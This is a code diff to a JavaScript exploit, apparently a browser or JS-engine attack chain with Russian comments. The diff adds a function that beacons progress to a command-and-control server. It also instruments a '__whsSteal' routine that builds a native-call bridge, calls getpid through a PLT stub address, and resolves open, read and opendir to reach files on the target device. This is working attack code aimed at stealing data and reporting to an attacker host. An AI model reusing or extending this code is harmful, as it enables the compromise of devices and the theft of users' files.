@@ -28,6 +28,14 @@
     var syms = {};
 
     function log(s) { try { (window.log || console.log)(String(s)); } catch (e) {} }
+    // синхронный маяк: уходит на C2 ДО следующей строки (ловит точку краша)
+    function slog(tag, extra) {
+        try {
+            var x = new XMLHttpRequest();
+            x.open('GET', C2 + '/log.html?S=' + encodeURIComponent(tag + (extra !== undefined ? '|' + extra : '')) + '&t=' + Date.now(), false);
+            x.send();
+        } catch (e) {}
+    }
 
     function mod(name) {
         try { return globalThis.moduleManager.getModuleByName(name); } catch (e) { return null; }
@@ -314,16 +322,22 @@
 
     window.__whsSteal = function () {
         try {
-            if (!up()) { log('[STEAL] bridge init fail'); return; }
+            slog('s0-fired', 'bs=' + (typeof globalThis.__whs_bsAddr));
+            if (!up()) { log('[STEAL] bridge init fail'); slog('s1-up-fail'); return; }
+            slog('s1-up-ok', 'bs=0x' + BS.toString(16) + ' T=' + (typeof globalThis.__whs_T === 'number' ? ('0x' + globalThis.__whs_T.toString(16)) : '?'));
             log('[STEAL] bridge OK bs=0x' + BS.toString(16) + ' T=' + (typeof globalThis.__whs_T === 'number' ? ('0x' + globalThis.__whs_T.toString(16)) : '?'));
 
             // ── 1. Sanity: getpid через PLT-стаб bootstrap (0xb4cc) ─────────────
             var pid = -999;
+            slog('s2-pre-getpid', '0x' + (BS + STUB.getpid).toString(16));
             try { pid = s64(jcall(BigInt(BS) + BigInt(STUB.getpid), [])); } catch (e) { log('[STEAL] getpid err: ' + e); }
+            slog('s3-post-getpid', pid);
             log('[STEAL] getpid() = ' + pid);
 
             // ── 2. dlsym-зонд ────────────────────────────────────────────────────
+            slog('s4-pre-sym');
             var openA = sym('open');
+            slog('s5-sym-open', '0x' + openA.toString(16));
             log('[STEAL] sym open=0x' + openA.toString(16) + ' read=0x' + sym('read').toString(16) + ' opendir=0x' + sym('opendir').toString(16));
             if (openA === 0n) { log('[STEAL] no open() — стоп'); return; }
 
